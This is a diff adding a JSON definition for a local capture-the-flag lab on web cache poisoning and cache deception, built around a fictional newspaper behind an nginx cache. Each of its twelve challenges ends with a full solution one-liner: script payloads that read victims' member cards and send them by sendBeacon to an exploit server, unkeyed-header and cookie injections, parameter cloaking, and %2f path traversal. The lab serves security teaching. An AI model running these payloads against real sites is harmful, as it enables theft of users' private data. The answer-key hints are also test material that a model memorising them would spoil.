@@ -1,0 +1,228 @@
+{
+  "id": "cache-poisoning",
+  "order": 270,
+  "title": "Web cache poisoning and deception",
+  "flag_prefix": "cache",
+  "app": "Late Edition",
+  "app_kind": "a small-town weekly behind a real cache",
+  "summary": "A newspaper whose pages are printed once by the newsroom and handed out by an nginx cache. A staff page kept for whoever asks, a header that moves the front page's script, an account page that ends like a file, a cookie written into a script, tracking parameters the cache ignores, an error kept for everybody, a redirect kept for a script, a copy per browser, a callback sent twice, a missing page keyed by its tidy address, a folder reached through %2f, and an API that wants a header.",
+  "stack": [
+    "nginx (the cache)",
+    "PHP 8.3",
+    "Apache",
+    "SQLite",
+    "headless Chromium"
+  ],
+  "compose": "cache-poisoning",
+  "services": [
+    {
+      "name": "Late Edition",
+      "url": "http://127.0.0.1:8520"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8521"
+    },
+    {
+      "name": "The Reader",
+      "url": "http://127.0.0.1:8522"
+    }
+  ],
+  "brief": [
+    "Late Edition is the weekly of Tidewick and Ossendale. Its newsroom writes the pages, and readers never ask the newsroom for one: an nginx stands in front, fetches a page the first time it is asked for and hands the same copy to everybody after that. What makes two requests the same page is the cache key, and the press sets it section by section.",
+    "Two things go wrong with that. Poisoning: something in my request changes the page and is not part of the key, so the copy made for me is handed to everybody. Deception: a reader's private page is kept under an address I can ask for too. Neither needs a bug that works on its own. Both need a reader, and the lab has ten."
+  ],
+  "rules": [
+    "In scope: Late Edition on 127.0.0.1:8520 and its tablet application, the Reader, on 127.0.0.1:8522. The exploit server on localhost:8521 is your own site.",
+    "Flags look like FLAG{cache_xxxxxxxx} and are dealt again for every new container.",
+    "Every answer says whether it is a copy: X-Cache-Status is MISS, HIT or EXPIRED, and missing where no copy is ever kept. /colophon says how long copies last. The cache's own rules are in the repository, labs/cache-poisoning/docker/nginx.conf, for when you want to play with the configuration in hand.",
+    "Try things on an address nobody else uses: add ?cb=1234 with a number of your own. Without it, what you break is broken for every reader until the copy expires. One section ignores it. Find out which before you trust it.",
+    "nginx cannot be told to throw a copy away. A page is kept fifteen seconds, and your request only becomes the copy when it is the first one after the old copy expired. So repeat it until it takes, and check after you attack, never before: a check that comes first becomes the copy.",
+    "Seven readers open the one page they always read, signed in, when you ask them from the exploit server (they do not open your page): Inés the front page, Jonás the weather, Olalla the Coast section, Bruno the crossword, Pilar the letters, Xoán the tides, Anxo an old bookmark, /archive/1998. Three open the page you send them: Marta, a subscriber, Rosalía, the editor, and Carme, who reads with the Reader.",
+    "Subscribe to see what a reader has: an account page at /account and a reader's card at /members/card.",
+    "Broke something for good? `docker compose restart cache-poisoning` empties the cache and puts the paper back. Flags and progress are kept."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "proofs",
+      "tier": "easy",
+      "points": 100,
+      "title": "Thursday's front page",
+      "where": "/proofs/today",
+      "objective": "The newsroom keeps the proofs of this week's front page at /proofs/today, for staff. You are not staff. Read what they are holding back.",
+      "hints": [
+        "/robots.txt names the folders the paper would rather keep out of sight. Ask for /proofs/today several times, a few seconds apart, and compare the answers and their X-Cache-Status.",
+        "An answer printed for you (MISS) is a redirect to the newsroom's sign-in. A copy (HIT) is whatever was printed for the one who asked before you, and the cache did not ask who that was. The night desk opens the proofs every three quarters of a minute.",
+        "for i in $(seq 1 12); do curl -s -i http://127.0.0.1:8520/proofs/today | grep -o 'X-Cache-Status: [A-Z]*\\|FLAG{[^}]*}'; sleep 4; done"
+      ],
+      "technique": "A private answer kept in a shared cache: the key has no session in it and the cache ignores Cache-Control",
+      "ref": "#stored"
+    },
+    {
+      "id": "host",
+      "tier": "easy",
+      "points": 100,
+      "title": "Where the script comes from",
+      "where": "the front page, /",
+      "objective": "Inés reads the front page, signed in. Her reader's card, /members/card, has a number on it. Get the number.",
+      "hints": [
+        "The last line of the front page loads a script, with a host in front of its address. Where does the newsroom take that host from? Try the usual headers on an address of your own: curl -s 'http://127.0.0.1:8520/?cb=1' -H 'X-Forwarded-Host: zqx.example' | grep zqx",
+        "The header moves the script and is not part of the key: ask for the same address again without it. Put a script of your own on the exploit server at that path, /assets/js/edition.js, with Content-Type: text/javascript. It runs on the paper's origin in the browser of whoever is handed the copy, so it can fetch /members/card and send it to you.",
+        "curl -s -o /dev/null http://localhost:8521/_/clear -d ''; curl -s -o /dev/null http://localhost:8521/_/save -d path=/assets/js/edition.js --data-urlencode 'headers=Content-Type: text/javascript' --data-urlencode \"body=fetch('/members/card').then(r=>r.text()).then(t=>navigator.sendBeacon('http://localhost:8521/c',t))\"; until curl -s -o /dev/null http://127.0.0.1:8520/ -H 'X-Forwarded-Host: localhost:8521'; curl -s http://127.0.0.1:8520/ | grep -q localhost:8521; do sleep 2; done; curl -s -o /dev/null http://localhost:8521/_/deliver -d victim=ines -d path=/assets/js/edition.js; sleep 9; curl -s http://localhost:8521/_/state.json | grep -o 'FLAG{[^}]*}' | sort -u"
+      ],
+      "technique": "Poisoning through an unkeyed header: X-Forwarded-Host decides where a script is loaded from",
+      "ref": "#headers"
+    },
+    {
+      "id": "account",
+      "tier": "easy",
+      "points": 100,
+      "title": "A page that ends like a file",
+      "where": "/account",
+      "objective": "Marta is a subscriber, and she opens any page you send her. Her account page shows the delivery code her driver asks for. Read it.",
+      "hints": [
+        "Subscribe and look at your own /account. Then look at how the cache treats files: curl -s -i http://127.0.0.1:8520/assets/site.css | grep X-Cache-Status, twice. What makes something a file, for the cache?",
+        "Its ending. And for the newsroom everything under /account/ is the account page. So /account/anything.css is a private page that the cache keeps for a minute and hands to whoever asks. Try it with your own session, then without one.",
+        "N=zz$RANDOM; curl -s -o /dev/null http://localhost:8521/_/save -d path=/m --data-urlencode \"body=<script>location='http://127.0.0.1:8520/account/$N.css'</script>\"; curl -s -o /dev/null http://localhost:8521/_/deliver -d victim=marta -d path=/m; sleep 9; curl -s http://127.0.0.1:8520/account/$N.css | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "Cache deception: a static-file rule by extension, and an application that serves the private page under any longer path",
+      "ref": "#deception"
+    },
+    {
+      "id": "cookie",
+      "tier": "medium",
+      "points": 200,
+      "title": "Your edition",
+      "where": "/weather",
+      "objective": "Jonás reads the weather page, signed in. Get the number on his reader's card.",
+      "hints": [
+        "Choose an edition on the weather page and read the source of what comes back: your choice is in a cookie, and the cookie is written into a script.",
+        "Quotes arrive with a backslash in front, so the string cannot be closed. The script block can: </script> ends it wherever it appears. PHP decodes %XX in a cookie, so anything can be sent, and backticks need no escaping.",
+        "curl -s -o /dev/null http://localhost:8521/_/clear -d ''; C='edition=%3C%2Fscript%3E%3Cscript%3Efetch(%60%2Fmembers%2Fcard%60).then(r%3D%3Er.text()).then(t%3D%3Enavigator.sendBeacon(%60http%3A%2F%2Flocalhost%3A8521%2Fc%60%2Ct))%3C%2Fscript%3E'; until curl -s -o /dev/null http://127.0.0.1:8520/weather -H \"Cookie: $C\"; curl -s http://127.0.0.1:8520/weather | grep -q sendBeacon; do sleep 2; done; curl -s -o /dev/null http://localhost:8521/_/save -d path=/x -d body=x; curl -s -o /dev/null http://localhost:8521/_/deliver -d victim=jonas -d path=/x; sleep 9; curl -s http://localhost:8521/_/state.json | grep -o 'FLAG{[^}]*}' | sort -u"
+      ],
+      "technique": "Poisoning through an unkeyed cookie that is written into an inline script",
+      "ref": "#cookies"
+    },
+    {
+      "id": "campaign",
+      "tier": "medium",
+      "points": 200,
+      "title": "From the newsletter",
+      "where": "/section/coast",
+      "objective": "Olalla reads the Coast section, signed in. Get the number on her reader's card.",
+      "hints": [
+        "Open /section/coast?page=1&utm_source=newsletter and look at the head of the page: the address you asked for is in a link, as you wrote it. Then find out what the cache looks at: the same page number with another utm_source, and X-Cache-Status.",
+        "Only `page` is in the key. The rest of the query is printed into the page and handed to everybody who asks for that page number, so ?cb= protects nobody here. A browser would encode a quote or a < in an address. curl sends them as they are, and the copy is kept as it was printed.",
+        "curl -s -o /dev/null http://localhost:8521/_/clear -d ''; until curl -s -o /dev/null \"http://127.0.0.1:8520/section/coast?utm_content=\\\"><script>fetch('/members/card').then(r=>r.text()).then(t=>navigator.sendBeacon('http://localhost:8521/c',t))</script>\"; curl -s http://127.0.0.1:8520/section/coast | grep -q sendBeacon; do sleep 2; done; curl -s -o /dev/null http://localhost:8521/_/save -d path=/x -d body=x; curl -s -o /dev/null http://localhost:8521/_/deliver -d victim=olalla -d path=/x; sleep 9; curl -s http://localhost:8521/_/state.json | grep -o 'FLAG{[^}]*}' | sort -u"
+      ],
+      "technique": "Poisoning through a query parameter the cache leaves out of the key",
+      "ref": "#params"
+    },
+    {
+      "id": "outage",
+      "tier": "medium",
+      "points": 200,
+      "title": "Is the paper up?",
+      "where": "/classifieds and /status",
+      "objective": "A monitor asks for the classifieds page the way a reader would, and opens an incident when the answer is not the page. An incident comes with a reference for the printer's night line. Get the reference without touching the newsroom itself.",
+      "hints": [
+        "The status page says what the monitor does. The classifieds are the one page for which the cache keeps whatever the newsroom answers. So make the newsroom answer something that is not the page.",
+        "Things a cache passes on and an application chokes on: a header that changes the method (X-HTTP-Method-Override), a header with a byte that is not allowed, a header longer than the server behind accepts. The error is kept, and for fifteen seconds it is the classifieds page.",
+        "until curl -s -o /dev/null http://127.0.0.1:8520/classifieds -H 'X-HTTP-Method-Override: DELETE'; [ \"$(curl -s -o /dev/null -w '%{http_code}' http://127.0.0.1:8520/classifieds)\" = 405 ]; do sleep 2; done; curl -s -o /dev/null http://127.0.0.1:8520/status; sleep 4; curl -s http://127.0.0.1:8520/status | grep -o 'FLAG{[^}]*}' | sort -u"
+      ],
+      "technique": "Cache-poisoned denial of service: an error caused by one request is kept for everybody",
+      "ref": "#errors"
+    },
+    {
+      "id": "redirect",
+      "tier": "medium",
+      "points": 200,
+      "title": "The old site",
+      "where": "/puzzle/",
+      "objective": "Bruno does the crossword, signed in. Get the number on his reader's card.",
+      "hints": [
+        "The crossword pages came over from the old site. Tell them what the old proxy used to tell them: curl -s -i 'http://127.0.0.1:8520/puzzle/?cb=1' -H 'X-Forwarded-Proto: https'",
+        "That redirect goes to http on the host the request came for, and X-Forwarded-Host says which host that was. Redirecting the page only sends the reader away. Redirecting the page's script, /puzzle/assets/crossword.js, makes the page run a script from your server. Redirects are kept here.",
+        "curl -s -o /dev/null http://localhost:8521/_/clear -d ''; curl -s -o /dev/null http://localhost:8521/_/save -d path=/puzzle/assets/crossword.js --data-urlencode 'headers=Content-Type: text/javascript' --data-urlencode \"body=fetch('/members/card').then(r=>r.text()).then(t=>navigator.sendBeacon('http://localhost:8521/c',t))\"; until curl -s -o /dev/null http://127.0.0.1:8520/puzzle/assets/crossword.js -H 'X-Forwarded-Proto: https' -H 'X-Forwarded-Host: localhost:8521'; [ \"$(curl -s -o /dev/null -w '%{http_code}' http://127.0.0.1:8520/puzzle/assets/crossword.js)\" = 301 ]; do sleep 2; done; curl -s -o /dev/null http://localhost:8521/_/deliver -d victim=bruno -d path=/puzzle/assets/crossword.js; sleep 9; curl -s http://localhost:8521/_/state.json | grep -o 'FLAG{[^}]*}' | sort -u"
+      ],
+      "technique": "Poisoning with two unkeyed headers: a cached redirect for a script resource",
+      "ref": "#redirects"
+    },
+    {
+      "id": "vary",
+      "tier": "hard",
+      "points": 300,
+      "title": "A copy for every browser",
+      "where": "/letters",
+      "objective": "Pilar reads the letters page, signed in. Get the number on her reader's card.",
+      "hints": [
+        "The letters page answers with Vary: User-Agent, so the cache keeps one copy per browser. And one of the headers a proxy uses to say where a site is mounted, X-Forwarded-Prefix, ends up in the form at the bottom.",
+        "Your poisoned copy is only handed to browsers that send exactly the User-Agent you sent, so you need Pilar's. A letter can carry a picture by its address: use one on the exploit server, ask Pilar to read the letters, and her browser tells the exploit server who it is.",
+        "curl -s -o /dev/null http://localhost:8521/_/clear -d ''; B=http://127.0.0.1:8520; E=http://localhost:8521; curl -s -o /dev/null $B/letters -d name=A -d town=B -d text=C --data-urlencode \"picture=$E/pic.png\"; curl -s -o /dev/null $E/_/save -d path=/l.js --data-urlencode 'headers=Content-Type: text/javascript' --data-urlencode \"body=fetch('/members/card').then(r=>r.text()).then(t=>navigator.sendBeacon('http://localhost:8521/c',t))\"; UA=; until [ -n \"$UA\" ]; do curl -s -o /dev/null $E/_/deliver -d victim=pilar -d path=/l.js; sleep 12; UA=$(curl -s $E/_/state.json | grep -o '\"uri\":\"/pic.png\",\"headers\":{[^}]*' | grep -o '\"User-Agent\":\"[^\"]*\"' | head -1 | cut -d'\"' -f4); done; until curl -s -o /dev/null $B/letters -A \"$UA\" -H \"X-Forwarded-Prefix: \\\"><script src=$E/l.js></script><i x=\\\"\"; curl -s $B/letters -A \"$UA\" | grep -q l.js; do sleep 2; done; curl -s -o /dev/null $E/_/deliver -d victim=pilar -d path=/l.js; sleep 9; curl -s http://localhost:8521/_/state.json | grep -o 'FLAG{[^}]*}' | sort -u"
+      ],
+      "technique": "Targeted poisoning: Vary: User-Agent splits the cache, and the victim's User-Agent is learnt through a resource she loads",
+      "ref": "#vary"
+    },
+    {
+      "id": "cloak",
+      "tier": "hard",
+      "points": 300,
+      "title": "High water",
+      "where": "/tides and /js/tides.js",
+      "objective": "Xoán checks the tide table, signed in. Get the number on his reader's card.",
+      "hints": [
+        "The tides page gets its table from a script, /js/tides.js?callback=showTides, and the script calls whatever function the address names. Ask for it with another callback and read X-Cache-Status: the callback is part of the key, so a copy with yours is no use to anybody.",
+        "Send the parameter twice. The cache keys on the first callback and PHP uses the last. The copy kept for ?callback=showTides can begin with code of yours, as long as it still ends in the name of a function: ...;showTides",
+        "curl -s -o /dev/null http://localhost:8521/_/clear -d ''; until curl -s -o /dev/null -G 'http://127.0.0.1:8520/js/tides.js?callback=showTides' --data-urlencode \"callback=fetch('/members/card').then(r=>r.text()).then(t=>navigator.sendBeacon('http://localhost:8521/c',t));showTides\"; curl -s 'http://127.0.0.1:8520/js/tides.js?callback=showTides' | grep -q sendBeacon; do sleep 2; done; curl -s -o /dev/null http://localhost:8521/_/save -d path=/x -d body=x; curl -s -o /dev/null http://localhost:8521/_/deliver -d victim=xoan -d path=/x; sleep 9; curl -s http://localhost:8521/_/state.json | grep -o 'FLAG{[^}]*}' | sort -u"
+      ],
+      "technique": "Parameter cloaking: the cache and the application disagree about which of two parameters with the same name counts",
+      "ref": "#cloaking"
+    },
+    {
+      "id": "notfound",
+      "tier": "hard",
+      "points": 300,
+      "title": "An old bookmark",
+      "where": "/archive/1998",
+      "objective": "Anxo still opens his bookmark of the archive, /archive/1998, signed in. The archive did not move to the new site. Get the number on his reader's card.",
+      "hints": [
+        "A page that does not exist shows its address the way it was written. Browsers always write < as %3C, so nothing comes of it. Unless the copy a browser is handed was printed for somebody who wrote it by hand. Is /zqx<b>1 the same page as /zqx%3Cb%3E1 for the cache? curl -s -i --path-as-is 'http://127.0.0.1:8520/zqx<b>1' and then the encoded one, and X-Cache-Status.",
+        "The key is the address tidied up: decoded, and with /../ resolved. Anxo's bookmark is /archive/1998, and an address can say anything and still tidy up to that: /ANYTHING/../archive/1998. Every slash inside ANYTHING is one more folder to climb out of, and a doubled slash counts once.",
+        "curl -s -o /dev/null http://localhost:8521/_/clear -d ''; curl -s -o /dev/null http://localhost:8521/_/save -d path=/n.js --data-urlencode 'headers=Content-Type: text/javascript' --data-urlencode \"body=fetch('/members/card').then(r=>r.text()).then(t=>navigator.sendBeacon('http://localhost:8521/c',t))\"; until curl -s -o /dev/null --path-as-is 'http://127.0.0.1:8520/<script/src=//localhost:8521/n.js></script>/../../../../../archive/1998'; curl -s http://127.0.0.1:8520/archive/1998 | grep -q n.js; do sleep 2; done; curl -s -o /dev/null http://localhost:8521/_/deliver -d victim=anxo -d path=/n.js; sleep 9; curl -s http://localhost:8521/_/state.json | grep -o 'FLAG{[^}]*}' | sort -u"
+      ],
+      "technique": "Poisoning through path normalisation: the key is the decoded, resolved path and the page reflects the raw one",
+      "ref": "#path"
+    },
+    {
+      "id": "static",
+      "tier": "hard",
+      "points": 300,
+      "title": "The editor's desk",
+      "where": "/newsroom/desk",
+      "objective": "Rosalía is the editor, and she opens any page you send her. Her desk, /newsroom/desk, has the combination of the safe on it. Nothing under /newsroom/ is ever kept by the cache. Read the desk.",
+      "hints": [
+        "For the newsroom, anything after /newsroom/desk/ is still the desk. For the cache, nothing under /newsroom/ is kept: curl -s -i http://127.0.0.1:8520/newsroom/desk/x.css has no X-Cache-Status at all. The cache makes that decision on the address after tidying it up.",
+        "%2f is a slash for the cache and three ordinary characters for the newsroom. /newsroom/desk/..%2f..%2fstatic/x is under /newsroom/desk/ for the newsroom, and /static/x for the cache, which keeps files for a minute whatever the newsroom says about them. A browser leaves %2f alone.",
+        "N=zz$RANDOM; curl -s -o /dev/null http://localhost:8521/_/save -d path=/r --data-urlencode \"body=<script>location='http://127.0.0.1:8520/newsroom/desk/..%2f..%2fstatic/$N'</script>\"; curl -s -o /dev/null http://localhost:8521/_/deliver -d victim=rosalia -d path=/r; sleep 9; curl -s http://127.0.0.1:8520/static/$N | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "Cache deception through a path the cache normalises and the origin does not: an encoded traversal into a cached folder",
+      "ref": "#traversal"
+    },
+    {
+      "id": "reader",
+      "tier": "final",
+      "points": 500,
+      "title": "A pass in a header",
+      "where": "the Reader, 127.0.0.1:8522",
+      "objective": "Carme reads the paper with the Reader, and she opens any page you send her. The Reader has no cookies: her pass lives in her browser and travels in a header. Her profile has the code of her letterbox. Read it.",
+      "hints": [
+        "Make a pass in the Reader and watch what it sends: the pass goes in X-Reader-Pass, added by /assets/reader.js. A link cannot make Carme's browser send a header. Her own copy of reader.js can.",
+        "reader.js asks for /api/issues/ followed by whatever ?issue= says, and a browser resolves ../ before it sends anything. /api/me answers with whatever comes after it. And the Reader's files are kept by their ending, like the paper's.",
+        "N=zz$RANDOM; curl -s -o /dev/null http://localhost:8521/_/save -d path=/c --data-urlencode \"body=<script>location='http://127.0.0.1:8522/read?issue=../me/$N.css'</script>\"; curl -s -o /dev/null http://localhost:8521/_/deliver -d victim=carme -d path=/c; sleep 9; curl -s http://127.0.0.1:8522/api/me/$N.css | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "Cache deception without cookies: a client-side path traversal makes the victim's own script request a cacheable address with her token",
+      "ref": "#token"
+    }
+  ]
+}
